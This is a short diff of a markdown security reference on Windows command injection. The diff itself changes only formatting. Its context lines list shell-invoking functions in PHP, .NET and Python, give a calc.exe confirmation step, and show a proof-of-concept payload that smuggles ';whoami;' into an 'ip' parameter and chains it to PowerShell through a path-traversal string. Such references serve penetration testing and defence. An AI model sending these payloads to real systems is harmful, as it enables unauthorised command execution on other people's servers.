@@ -79,7 +79,7 @@ Host: target.example.com
 ## Affected Contexts
 
 | Language / Framework | Vulnerable Function | Notes |
-|---|---|---|
+| --- | --- | --- |
 | PHP | `system()`, `shell_exec()`, `exec()`, `passthru()` | Default to `cmd.exe /c` on Windows |
 | .NET | `Process.Start` with `UseShellExecute=true` | Routes through `cmd.exe` |
 | Python | `subprocess.Popen` with `shell=True` | Uses `cmd.exe` on Windows |
@@ -90,6 +90,7 @@ Host: target.example.com
 **CONFIRM:** Submit `127.0.0.1/../../../../../../windows/system32/calc.exe` as arg to vuln `system()`. Confirm `calc.exe` executes via Task Manager or Sysmon Event ID 1.
 
 **POC:** PowerShell LOLBin chain to exec `whoami`:
+
 ```
 ip=127.0.0.1 ;whoami; /../../../../../windows/system32/WindowsPowerShell/v1.0/POWERSHELL.EXE
 ```
